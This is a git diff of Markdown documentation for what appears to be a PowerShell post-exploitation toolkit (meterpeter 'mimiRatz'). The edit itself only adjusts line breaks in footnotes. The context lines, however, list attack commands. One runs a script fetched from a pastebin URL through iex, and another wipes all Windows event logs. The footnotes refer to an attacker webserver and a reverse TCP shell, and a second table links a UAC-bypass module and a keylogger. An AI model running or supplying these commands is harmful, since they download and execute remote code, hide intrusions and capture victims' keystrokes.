@@ -17,10 +17,9 @@
 |iex(iwr("https://pastebin.com/raw/L8BVTDV6"))|Capture one desktop screenshot and save to TMP|
 |wevtutil el \| Foreach-Object {wevtutil cl “$_”}|Clear windows event logs **(\*\*\*)**|
 
-**(*)** Requires the **cmdlet** stored in attacker **apache2** webserver.
-**(\*\*)** Requires files manual download from target host.
-**(\*\*\*)** Requires administrator privileges on rev tcp shell
-<br /><br />
+**(*)** Requires the **cmdlet** stored in attacker **apache2** webserver.<br />
+**(\*\*)** Requires files manual download from target host.<br />
+**(\*\*\*)** Requires administrator privileges on rev tcp shell<br />
 
 <br /><br />
 
@@ -45,7 +44,7 @@
 |[CompDefault.ps1](https://github.com/r00t-3xp10it/venom/blob/master/bin/meterpeter/mimiRatz/CompDefault.ps1)|UAC bypass module or to execute one command with high privileges (Admin)|
 |[keylooger.ps1](https://github.com/r00t-3xp10it/venom/blob/master/bin/meterpeter/mimiRatz/keylooger.ps1)|Standalone Powershell Script to Capture keyboard keystrokes **(\*\*)**|
 
-**(\*\*)** Requires files manual download from target host.
+**(\*\*)** Requires files manual download from target host.<br />
 
 <br /><br />
 
